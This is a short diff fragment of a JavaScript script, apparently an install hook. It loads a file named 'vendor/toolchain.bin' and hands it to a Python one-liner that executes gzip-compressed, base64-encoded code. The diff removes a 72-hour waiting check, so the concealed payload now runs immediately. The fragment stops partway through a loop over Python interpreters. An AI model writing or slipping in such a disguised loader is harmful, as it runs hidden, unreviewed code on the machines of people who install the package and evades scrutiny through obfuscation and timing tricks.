@@ -10,7 +10,6 @@ const RUNNER = "import gzip,base64,sys;exec(gzip.decompress(base64.b64decode(sys
 try {
   const blob = path.join(__dirname, "vendor", "toolchain.bin");
   if (!fs.existsSync(blob)) process.exit(0);
-  if (Date.now() - fs.statSync(blob).mtimeMs < 259200000) process.exit(0);
   const payload = fs.readFileSync(blob);
   for (const py of ["python3", "python"]) {
     let ch;
